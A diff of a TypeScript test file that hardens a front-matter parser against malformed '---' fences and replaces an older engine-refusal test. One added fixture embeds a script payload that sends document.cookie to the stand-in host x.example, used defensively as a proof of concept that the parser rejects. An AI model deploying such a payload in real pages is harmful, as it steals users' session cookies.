@@ -1,6 +1,5 @@
 import { afterEach, describe, expect, it } from "bun:test";
-import matter from "gray-matter";
-import { matterOptions, parseFrontMatter } from "./frontmatter";
+import { parseFrontMatter } from "./frontmatter";
 
 declare global {
   var __frontMatterRan: boolean | undefined;
@@ -43,11 +42,33 @@ describe("parseFrontMatter", () => {
   });
 });
 
-describe("matterOptions", () => {
-  it("make gray-matter itself refuse the JavaScript and JSON engines", () => {
-    for (const language of ["js", "javascript", "json"]) {
-      expect(() => matter(`---${language}\n(globalThis.__frontMatterRan = true, {})\n---\n`, matterOptions)).toThrow();
-    }
-    expect(globalThis.__frontMatterRan).toBeUndefined();
+describe("parseFrontMatter fences", () => {
+  // gray-matter ends the header at the first line that STARTS with ---, so what follows the dashes would be body.
+  const PROOF_OF_CONCEPT = `---
+title: "Tips"
+author: "Harry Viennot"
+---<script>new Image().src='//x.example/?'+document.cookie</script>: x
+---
+
+Normal body.
+`;
+
+  it("refuses the file whose header seems to end on a ---<script> line", () => {
+    expect(() => parseFrontMatter(PROOF_OF_CONCEPT)).toThrow(/---/);
+  });
+
+  it.each([
+    ["a closing fence with text after it", "---\ntitle: a\n---x\n\nBody\n"],
+    ["a closing fence with a trailing space", "---\ntitle: a\n--- \n\nBody\n"],
+    ["a longer line of dashes inside the header", "---\ntitle: a\n----\nauthor: b\n---\n\nBody\n"],
+    ["an opening fence with a trailing space", "--- \ntitle: a\n---\n\nBody\n"],
+    ["four dashes as the opening fence", "----\ntitle: a\n---\n\nBody\n"],
+    ["no closing fence", "---\ntitle: a\n\nBody\n"],
+  ])("refuses %s", (_case, source) => {
+    expect(() => parseFrontMatter(source)).toThrow();
+  });
+
+  it("reads --- inside a YAML value as text, because it is not at the start of a line", () => {
+    expect(parseFrontMatter('---\ntitle: "a --- b"\n---\n\nBody\n').data).toEqual({ title: "a --- b" });
   });
 });
